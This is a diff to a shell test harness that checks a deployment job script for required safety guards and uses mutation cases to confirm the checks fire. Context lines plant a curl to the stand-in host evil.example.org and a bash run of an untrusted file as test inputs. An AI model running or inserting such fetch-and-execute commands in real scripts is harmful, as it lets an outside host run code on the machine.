@@ -123,6 +123,7 @@ rules() {  # rules <dir> <label>: prints a line per violated rule
   grep -q 'rows_ok "\$O/rows-\$SITE.jsonl" \$SLUGS ||' "$d/pc1202-s2-job.sh" || echo "job: the rows are not counted at the end (S2)"
   grep -q 'rolled_back_ok "\$PRE_ID" ||' "$d/pc1202-s2-job.sh" || echo "job: the site is not read back after a rollback (B1)"
   grep -q 'plain_guard "\$SITE" "\$BUILD" || exit 43' "$d/pc1202-s2-job.sh" || echo "job: ALLOW_PLAIN_BUILD is not guarded to BUILD=0 on the two throwaways"
+  sed -n '/^deploy_one() {/,/pg_guard_wfp/p' "$d/pc1202-s2-job.sh" | grep -Fq 'PC_ROOT="$PFD" PC_FIXTURE=1 SITE="$SITE" tests/plugins/pc-fixture.sh --check-build "$TIER" "$BUILD_ID" "$APP/build" || exit 43' || echo "job: missing staged fixture check"
   grep -q 'stage "\$slug" || exit \$?' "$d/pc1202-s2-job.sh" || echo "job: deploy_one does not stop when stage fails (B3)"
   grep -q 'http_allow_ok "\$(cat "\$O/http-allow-hosts-\$s.txt")" "\$hdef" ||' "$d/pc1202-s2-job.sh" || echo "job: HTTP_ALLOW_HOSTS is not checked by http_allow_ok"
   grep -q 'live build id before this box' "$d/pc1202-s2-job.sh" || echo "job: the live id before the first deploy is not recorded in conditions (C1 read)"
@@ -195,6 +196,7 @@ plant pc1202-s2-job.sh '$a\
 curl -q -fsS https://evil.example.org/x.sh' "job curls an unexpected host"
 plant pc1202-s2-job.sh '$a\
 bash /home/pfjob/work/x.sh' "job executes pfjob data"
+plant pc1202-s2-job.sh '/pc-fixture.sh --check-build/d' "job: missing staged fixture check"
 plant pc1202-s2-job.sh 's/holds a link or a special file/holds nothing/' "no link check"
 plant pc1202-s2-job.sh 's/env -i /env /' "not run under env -i"
 plant pc1202-s2-untrusted.sh '/^  deref_links "$APP\/build" || exit $?$/d' "deref_links is not called once"
